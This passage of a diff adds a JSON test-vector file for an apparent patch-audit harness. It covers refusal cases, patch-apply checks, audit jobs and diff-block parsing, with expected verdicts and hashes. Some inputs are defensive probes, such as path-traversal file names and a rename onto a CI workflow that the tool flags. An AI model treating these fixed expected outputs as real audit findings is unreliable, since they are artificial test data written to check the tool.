+      ".github/w065.yml",
+      ".github/w066.yml",
+      ".github/w067.yml",
+      ".github/w068.yml",
+      ".github/w069.yml",
+      ".github/w070.yml",
+      ".github/w071.yml",
+      ".github/w072.yml",
+      ".github/w073.yml",
+      ".github/w074.yml",
+      ".github/w075.yml",
+      ".github/w076.yml",
+      ".github/w077.yml",
+      ".github/w078.yml",
+      ".github/w079.yml",
+      ".github/w080.yml",
+      ".github/w081.yml",
+      ".github/w082.yml",
+      ".github/w083.yml",
+      ".github/w084.yml",
+      ".github/w085.yml",
+      ".github/w086.yml",
+      ".github/w087.yml",
+      ".github/w088.yml",
+      ".github/w089.yml",
+      ".github/w090.yml",
+      ".github/w091.yml",
+      ".github/w092.yml",
+      ".github/w093.yml",
+      ".github/w094.yml",
+      ".github/w095.yml",
+      ".github/w096.yml",
+      ".github/w097.yml",
+      ".github/w098.yml",
+      ".github/w099.yml"
+     ],
+     "secret_findings": [],
+     "files_changed": 120,
+     "paths": [
+      ".github/w000.yml",
+      ".github/w001.yml",
+      ".github/w002.yml",
+      ".github/w003.yml",
+      ".github/w004.yml",
+      ".github/w005.yml",
+      ".github/w006.yml",
+      ".github/w007.yml",
+      ".github/w008.yml",
+      ".github/w009.yml",
+      ".github/w010.yml",
+      ".github/w011.yml",
+      ".github/w012.yml",
+      ".github/w013.yml",
+      ".github/w014.yml",
+      ".github/w015.yml",
+      ".github/w016.yml",
+      ".github/w017.yml",
+      ".github/w018.yml",
+      ".github/w019.yml",
+      ".github/w020.yml",
+      ".github/w021.yml",
+      ".github/w022.yml",
+      ".github/w023.yml",
+      ".github/w024.yml",
+      ".github/w025.yml",
+      ".github/w026.yml",
+      ".github/w027.yml",
+      ".github/w028.yml",
+      ".github/w029.yml",
+      ".github/w030.yml",
+      ".github/w031.yml",
+      ".github/w032.yml",
+      ".github/w033.yml",
+      ".github/w034.yml",
+      ".github/w035.yml",
+      ".github/w036.yml",
+      ".github/w037.yml",
+      ".github/w038.yml",
+      ".github/w039.yml",
+      ".github/w040.yml",
+      ".github/w041.yml",
+      ".github/w042.yml",
+      ".github/w043.yml",
+      ".github/w044.yml",
+      ".github/w045.yml",
+      ".github/w046.yml",
+      ".github/w047.yml",
+      ".github/w048.yml",
+      ".github/w049.yml",
+      ".github/w050.yml",
+      ".github/w051.yml",
+      ".github/w052.yml",
+      ".github/w053.yml",
+      ".github/w054.yml",
+      ".github/w055.yml",
+      ".github/w056.yml",
+      ".github/w057.yml",
+      ".github/w058.yml",
+      ".github/w059.yml",
+      ".github/w060.yml",
+      ".github/w061.yml",
+      ".github/w062.yml",
+      ".github/w063.yml",
+      ".github/w064.yml",
+      ".github/w065.yml",
+      ".github/w066.yml",
+      ".github/w067.yml",
+      ".github/w068.yml",
+      ".github/w069.yml",
+      ".github/w070.yml",
+      ".github/w071.yml",
+      ".github/w072.yml",
+      ".github/w073.yml",
+      ".github/w074.yml",
+      ".github/w075.yml",
+      ".github/w076.yml",
+      ".github/w077.yml",
+      ".github/w078.yml",
+      ".github/w079.yml",
+      ".github/w080.yml",
+      ".github/w081.yml",
+      ".github/w082.yml",
+      ".github/w083.yml",
+      ".github/w084.yml",
+      ".github/w085.yml",
+      ".github/w086.yml",
+      ".github/w087.yml",
+      ".github/w088.yml",
+      ".github/w089.yml",
+      ".github/w090.yml",
+      ".github/w091.yml",
+      ".github/w092.yml",
+      ".github/w093.yml",
+      ".github/w094.yml",
+      ".github/w095.yml",
+      ".github/w096.yml",
+      ".github/w097.yml",
+      ".github/w098.yml",
+      ".github/w099.yml"
+     ],
+     "lines_added": 120,
+     "lines_removed": 120,
+     "touches_tests": false,
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "refused: empty",
+   "patch": "",
+   "options": {},
+   "expect": {
+    "refused": {
+     "code": "bad_patch",
+     "field": "patch"
+    }
+   }
+  },
+  {
+   "name": "refused: not text",
+   "patch": 42,
+   "options": {},
+   "expect": {
+    "refused": {
+     "code": "bad_patch",
+     "field": "patch"
+    }
+   }
+  },
+  {
+   "name": "refused: lone surrogate",
+   "patch": "x\ud800",
+   "options": {},
+   "expect": {
+    "refused": {
+     "code": "bad_patch",
+     "field": "patch"
+    }
+   }
+  },
+  {
+   "name": "refused: forbid_paths with a backslash",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "forbid_paths": [
+     "a\\b"
+    ]
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_forbid_paths",
+     "field": "forbid_paths"
+    }
+   }
+  },
+  {
+   "name": "refused: forbid_paths not a list",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "forbid_paths": "src/"
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_forbid_paths",
+     "field": "forbid_paths"
+    }
+   }
+  },
+  {
+   "name": "refused: forbid_paths too many",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "forbid_paths": [
+     "p0",
+     "p1",
+     "p2",
+     "p3",
+     "p4",
+     "p5",
+     "p6",
+     "p7",
+     "p8",
+     "p9",
+     "p10",
+     "p11",
+     "p12",
+     "p13",
+     "p14",
+     "p15",
+     "p16",
+     "p17",
+     "p18",
+     "p19",
+     "p20",
+     "p21",
+     "p22",
+     "p23",
+     "p24",
+     "p25",
+     "p26",
+     "p27",
+     "p28",
+     "p29",
+     "p30",
+     "p31",
+     "p32",
+     "p33",
+     "p34",
+     "p35",
+     "p36",
+     "p37",
+     "p38",
+     "p39",
+     "p40",
+     "p41",
+     "p42",
+     "p43",
+     "p44",
+     "p45",
+     "p46",
+     "p47",
+     "p48",
+     "p49",
+     "p50"
+    ]
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_forbid_paths",
+     "field": "forbid_paths"
+    }
+   }
+  },
+  {
+   "name": "refused: require_tests not a boolean",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "options": {
+    "require_tests": 1
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_require_tests",
+     "field": "require_tests"
+    }
+   }
+  }
+ ],
+ "apply": [
+  {
+   "name": "applies",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "files": {
+    "README.md": "hello\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "context mismatch",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "files": {
+    "README.md": "goodbye\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "context_mismatch: README.md (hunk 1)"
+     ]
+    }
+   }
+  },
+  {
+   "name": "missing file",
+   "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+   "files": {
+    "other.md": "hello\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "missing_file: README.md"
+     ]
+    }
+   }
+  },
+  {
+   "name": "stated line is wrong (no offset)",
+   "patch": "--- a/x\n+++ b/x\n@@ -2 +2 @@\n-a\n+b\n",
+   "files": {
+    "x": "a\nz\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "context_mismatch: x (hunk 1)"
+     ]
+    }
+   }
+  },
+  {
+   "name": "second hunk mismatches",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+A\n@@ -3 +3 @@\n-c\n+C\n",
+   "files": {
+    "x": "a\nb\nq\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "context_mismatch: x (hunk 2)"
+     ]
+    }
+   }
+  },
+  {
+   "name": "new file",
+   "patch": "diff --git a/n.txt b/n.txt\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/n.txt\n@@ -0,0 +1,1 @@\n+a\n",
+   "files": {
+    "x": "y\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "new file already there",
+   "patch": "diff --git a/x b/x\nnew file mode 100644\nindex 0000000..3333333\n--- /dev/null\n+++ b/x\n@@ -0,0 +1,1 @@\n+a\n",
+   "files": {
+    "x": "y\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "already_exists: x"
+     ]
+    }
+   }
+  },
+  {
+   "name": "delete, whole file",
+   "patch": "diff --git a/x b/x\ndeleted file mode 100644\n--- a/x\n+++ /dev/null\n@@ -1,2 +0,0 @@\n-a\n-b\n",
+   "files": {
+    "x": "a\nb\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "delete, file longer than the hunk",
+   "patch": "diff --git a/x b/x\ndeleted file mode 100644\n--- a/x\n+++ /dev/null\n@@ -1 +0,0 @@\n-a\n",
+   "files": {
+    "x": "a\nb\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "delete_incomplete: x"
+     ]
+    }
+   }
+  },
+  {
+   "name": "rename with a hunk",
+   "patch": "diff --git a/a.txt b/b.txt\nsimilarity index 50%\nrename from a.txt\nrename to b.txt\n--- a/a.txt\n+++ b/b.txt\n@@ -1 +1 @@\n-a\n+b\n",
+   "files": {
+    "a.txt": "a\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "rename onto an existing file",
+   "patch": "diff --git a/a.txt b/b.txt\nrename from a.txt\nrename to b.txt\n--- a/a.txt\n+++ b/b.txt\n@@ -1 +1 @@\n-a\n+b\n",
+   "files": {
+    "a.txt": "a\n",
+    "b.txt": "b\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "already_exists: b.txt"
+     ]
+    }
+   }
+  },
+  {
+   "name": "file without a final newline, kept",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,2 +1,2 @@\n-a\n+A\n b\n\\ No newline at end of file\n",
+   "files": {
+    "x": "a\nb"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "file without a final newline, marker missing",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,2 +1,2 @@\n-a\n+A\n b\n",
+   "files": {
+    "x": "a\nb"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "context_mismatch: x (hunk 1)"
+     ]
+    }
+   }
+  },
+  {
+   "name": "newline added at the end",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n\\ No newline at end of file\n+a\n",
+   "files": {
+    "x": "a"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "newline removed at the end",
+   "patch": "--- a/x\n+++ b/x\n@@ -1 +1 @@\n-a\n+a\n\\ No newline at end of file\n",
+   "files": {
+    "x": "a\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "CRLF file and CRLF patch",
+   "patch": "--- a/x\r\n+++ b/x\r\n@@ -1,2 +1,2 @@\r\n a\r\n-b\r\n+c\r\n",
+   "files": {
+    "x": "a\r\nb\r\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "CRLF patch against an LF file",
+   "patch": "--- a/x\r\n+++ b/x\r\n@@ -1 +1 @@\r\n-a\r\n+b\r\n",
+   "files": {
+    "x": "a\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "context_mismatch: x (hunk 1)"
+     ]
+    }
+   }
+  },
+  {
+   "name": "traditional x.orig against x",
+   "patch": "--- x.orig\n+++ x\n@@ -1 +1 @@\n-a\n+b\n",
+   "files": {
+    "x": "a\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "malformed patch",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,2 +1 @@\n-a\n+b\n",
+   "files": {
+    "x": "a\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": false,
+     "apply_problems": [
+      "malformed_patch"
+     ]
+    }
+   }
+  },
+  {
+   "name": "pure insertion after line 1",
+   "patch": "--- a/x\n+++ b/x\n@@ -1,0 +2 @@\n+b\n",
+   "files": {
+    "x": "a\nc\n"
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  },
+  {
+   "name": "empty file gets content",
+   "patch": "--- a/x\n+++ b/x\n@@ -0,0 +1 @@\n+a\n",
+   "files": {
+    "x": ""
+   },
+   "expect": {
+    "value": {
+     "applies_cleanly": true,
+     "apply_problems": []
+    }
+   }
+  }
+ ],
+ "jobs": [
+  {
+   "name": "clean job, no files",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n"
+   },
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "dba29998f0367354276366b7ad6abca7d4fbc1a9676e134b3fba0461a72ac551",
+     "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+     "verdict": "clean",
+     "patch_audit": {
+      "clean": true,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       "README.md"
+      ],
+      "lines_added": 1,
+      "lines_removed": 1,
+      "touches_tests": false,
+      "require_tests": false,
+      "applies_cleanly": null,
+      "apply_problems": []
+     },
+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+     ]
+    }
+   }
+  },
+  {
+   "name": "clean job that applies",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "hello\n"
+    }
+   },
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "0e4e0571508b97519d8cb6a150769961a1ac76f6c4e23570de52163ab8447324",
+     "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+     "verdict": "clean",
+     "patch_audit": {
+      "clean": true,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       "README.md"
+      ],
+      "lines_added": 1,
+      "lines_removed": 1,
+      "touches_tests": false,
+      "require_tests": false,
+      "applies_cleanly": true,
+      "apply_problems": []
+     },
+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+      "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+     ]
+    }
+   }
+  },
+  {
+   "name": "clean audit that does not apply",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "README.md": "nope\n"
+    }
+   },
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "9472009b16a522f2a9bd14414635ca86ba261659eaf6cda6e2fdfcdf423f3022",
+     "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+     "verdict": "flagged",
+     "patch_audit": {
+      "clean": true,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       "README.md"
+      ],
+      "lines_added": 1,
+      "lines_removed": 1,
+      "touches_tests": false,
+      "require_tests": false,
+      "applies_cleanly": false,
+      "apply_problems": [
+       "context_mismatch: README.md (hunk 1)"
+      ]
+     },
+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+      "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+     ]
+    }
+   }
+  },
+  {
+   "name": "flagged: rename onto CI",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/.github/workflows/ci.yml\nsimilarity index 100%\nrename from README.md\nrename to .github/workflows/ci.yml\n"
+   },
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "bbc22434d3e73faaa9b03ab9d7a6481ff2dec0b86932f208282c3224a79f2d1a",
+     "patch_sha256": "67f75dfa5bc1460f51a3671824e62e97d7c45fd9e3c076ff9b6797448d15c455",
+     "verdict": "flagged",
+     "patch_audit": {
+      "clean": false,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [
+       ".github/workflows/ci.yml"
+      ],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       ".github/workflows/ci.yml"
+      ],
+      "lines_added": 0,
+      "lines_removed": 0,
+      "touches_tests": false,
+      "require_tests": false,
+      "applies_cleanly": null,
+      "apply_problems": []
+     },
+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+     ]
+    }
+   }
+  },
+  {
+   "name": "flagged: forbid_paths and require_tests",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/src/pay.py b/src/pay.py\nindex 1111111..2222222 100644\n--- a/src/pay.py\n+++ b/src/pay.py\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "forbid_paths": [
+     "src/pay.py"
+    ],
+    "require_tests": true
+   },
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "81a2d7ee8306e6d0335f03bbf4deffe45bef4363fd126c9f3d79c20cad249a04",
+     "patch_sha256": "c2cde77534e543e36b26564e1c81ed93e7fb4a2bb452208f8e17d75e849dd93a",
+     "verdict": "flagged",
+     "patch_audit": {
+      "clean": false,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [
+       "src/pay.py"
+      ],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       "src/pay.py"
+      ],
+      "lines_added": 1,
+      "lines_removed": 1,
+      "touches_tests": false,
+      "require_tests": true,
+      "applies_cleanly": null,
+      "apply_problems": []
+     },
+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found."
+     ]
+    }
+   }
+  },
+  {
+   "name": "files in code point order",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "b.txt": "b",
+     "README.md": "hello\n",
+     "A.txt": "a",
+     "_.txt": "_"
+    }
+   },
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-result/1",
+     "job_type": "patch-audit",
+     "job_sha256": "3f3c5c71217ec870dd2b3cd97d99ef522a7a1ba044ce4ccfae3b1711ab52d943",
+     "patch_sha256": "9bb0650d2c4d8bf4df99a0e9c9a6abc9c94486b8071bdf5332873e55cf488487",
+     "verdict": "clean",
+     "patch_audit": {
+      "clean": true,
+      "hunk_integrity_ok": true,
+      "problems": [],
+      "unsafe_paths": [],
+      "sensitive_paths": [],
+      "secret_findings": [],
+      "files_changed": 1,
+      "paths": [
+       "README.md"
+      ],
+      "lines_added": 1,
+      "lines_removed": 1,
+      "touches_tests": false,
+      "require_tests": false,
+      "applies_cleanly": true,
+      "apply_problems": []
+     },
+     "limitations": [
+      "Nothing ran: the patch text was read in-process by a deterministic analyzer. A clean verdict means none of its checks fired, not that the patch is correct or safe to merge.",
+      "Secrets are looked for in added lines only, by a fixed list of token patterns (private keys, GitHub, AWS and sk- keys); a secret in any other form is not found.",
+      "applies_cleanly: each hunk was matched against the given files at its stated lines (no offset, no fuzz) in memory; git was not run."
+     ]
+    }
+   }
+  },
+  {
+   "name": "refused: unknown field",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "service": "patch-audit"
+   },
+   "expect": {
+    "refused": {
+     "code": "unknown_field",
+     "field": "service"
+    }
+   }
+  },
+  {
+   "name": "refused: no patch",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit"
+   },
+   "expect": {
+    "refused": {
+     "code": "missing_field",
+     "field": "patch"
+    }
+   }
+  },
+  {
+   "name": "refused: wrong protocol",
+   "job": {
+    "protocol": "valun-harness-job/2",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n"
+   },
+   "expect": {
+    "refused": {
+     "code": "wrong_protocol",
+     "field": "protocol"
+    }
+   }
+  },
+  {
+   "name": "refused: bad job_type",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "fuzz",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n"
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_job_type",
+     "field": "job_type"
+    }
+   }
+  },
+  {
+   "name": "refused: files not an object",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": [
+     [
+      "a",
+      "b"
+     ]
+    ]
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_files",
+     "field": "files"
+    }
+   }
+  },
+  {
+   "name": "refused: file path escapes",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "../x": "a"
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_path",
+     "field": "files"
+    }
+   }
+  },
+  {
+   "name": "refused: file path absolute",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "/x": "a"
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_path",
+     "field": "files"
+    }
+   }
+  },
+  {
+   "name": "refused: file content not text",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "x": 1
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_content",
+     "field": "x"
+    }
+   }
+  },
+  {
+   "name": "refused: file content with a NUL",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "x": "a\u0000"
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_content",
+     "field": "x"
+    }
+   }
+  },
+  {
+   "name": "refused: same path in two cases",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "X.txt": "a",
+     "x.txt": "b"
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "duplicate_path",
+     "field": "x.txt"
+    }
+   }
+  },
+  {
+   "name": "refused: a file and a folder",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "a": "x",
+     "a/b": "y"
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "duplicate_path",
+     "field": "a/b"
+    }
+   }
+  },
+  {
+   "name": "refused: too many files",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "files": {
+     "f0": "",
+     "f1": "",
+     "f2": "",
+     "f3": "",
+     "f4": "",
+     "f5": "",
+     "f6": "",
+     "f7": "",
+     "f8": "",
+     "f9": "",
+     "f10": "",
+     "f11": "",
+     "f12": "",
+     "f13": "",
+     "f14": "",
+     "f15": "",
+     "f16": "",
+     "f17": "",
+     "f18": "",
+     "f19": "",
+     "f20": "",
+     "f21": "",
+     "f22": "",
+     "f23": "",
+     "f24": "",
+     "f25": "",
+     "f26": "",
+     "f27": "",
+     "f28": "",
+     "f29": "",
+     "f30": "",
+     "f31": "",
+     "f32": ""
+    }
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_files",
+     "field": "files"
+    }
+   }
+  },
+  {
+   "name": "refused: require_tests not a boolean",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "job_type": "patch-audit",
+    "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+    "require_tests": "yes"
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_require_tests",
+     "field": "require_tests"
+    }
+   }
+  },
+  {
+   "name": "refused: an entry bundle is not a patch-audit job",
+   "job": {
+    "protocol": "valun-harness-job/1",
+    "service": "repro-check",
+    "entry": "a.py",
+    "files": [
+     {
+      "path": "a.py",
+      "content": "print(1)"
+     }
+    ]
+   },
+   "expect": {
+    "refused": {
+     "code": "bad_job_type",
+     "field": "job_type"
+    }
+   }
+  }
+ ],
+ "parse": [
+  {
+   "name": "diff block",
+   "text": "Please audit this:\n\n```diff\ndiff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n```\n",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "job_type": "patch-audit",
+     "patch": "diff --git a/README.md b/README.md\nindex 1111111..2222222 100644\n--- a/README.md\n+++ b/README.md\n@@ -1 +1 @@\n-hello\n+hello, world\n",
+     "files": {},
+     "forbid_paths": [],
+     "require_tests": false
+    }
+   }
+  },
+  {
+   "name": "patch block, four backticks, CRLF",
+   "text": "Audit:\r\n````patch\r\ndiff --git a/README.md b/README.md\r\nindex 1111111..2222222 100644\r\n--- a/README.md\r\n+++ b/README.md\r\n@@ -1 +1 @@\r\n-hello\r\n+hello, world\r\n````\r\n",
+   "expect": {
+    "value": {
+     "protocol": "valun-harness-job/1",
+     "job_type": "patch-audit",
